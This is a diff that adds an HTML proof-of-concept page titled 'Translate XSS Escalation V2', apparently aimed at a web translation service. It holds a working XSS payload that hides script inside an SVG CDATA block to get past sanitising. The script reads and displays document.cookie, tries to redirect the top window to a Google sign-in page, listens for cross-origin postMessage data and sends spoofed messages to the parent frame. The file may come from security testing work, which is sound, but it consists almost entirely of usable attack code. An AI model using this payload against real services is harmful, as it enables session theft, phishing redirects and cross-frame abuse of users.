@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html>
+<head><title>Translate XSS Escalation V2</title></head>
+<body>
+<h1>Escalation V2</h1>
+
+<!-- Vector 1: SVG CDATA (More robust against translation engine breakages) -->
+<svg><desc><![CDATA[</desc>
+<script>
+    console.log("🔥 [XSS Executed] URL: ", window.location.href);
+    console.log("🔥 [Cookie Check] : ", document.cookie);
+    
+    // Cookie test UI
+    var d = document.createElement('div');
+    d.style = 'background:yellow;padding:10px;border:2px solid red;margin-top:20px;';
+    d.innerHTML = '<h3>XSS Results</h3><p>Cookies: '+ (document.cookie || 'None') + '</p>';
+    document.body.appendChild(d);
+
+    // Sandbox Escape Test - Can we redirect?
+    var btn = document.createElement('button');
+    btn.innerText = "Test Redirect to Google Login";
+    btn.style = "font-size:20px;padding:10px;";
+    btn.onclick = function() {
+        try {
+            window.top.location = "https://accounts.google.com/signin";
+            console.log("Redirecting top window...");
+        } catch(e) {
+            console.error("Top redirect blocked (Sandboxed): " + e.message);
+            window.location = "https://accounts.google.com/signin";
+        }
+    };
+    document.body.appendChild(btn);
+</script>
+]]></svg>
+
+<!-- Vector 2: PostMessage listener and spoofing -->
+<script>
+    window.addEventListener("message", function(e) {
+        console.log("📩 Intercepted postMessage from: " + e.origin, e.data);
+        var p = document.createElement('p');
+        p.innerText = "Received message from " + e.origin + ": " + JSON.stringify(e.data);
+        document.body.appendChild(p);
+    }, false);
+    
+    // Attempt to spoof messages back to parent
+    try {
+        window.parent.postMessage("malicious_data", "*");
+        console.log("Sent message to parent.");
+    } catch(e) {}
+</script>
+
+</body>
+</html>
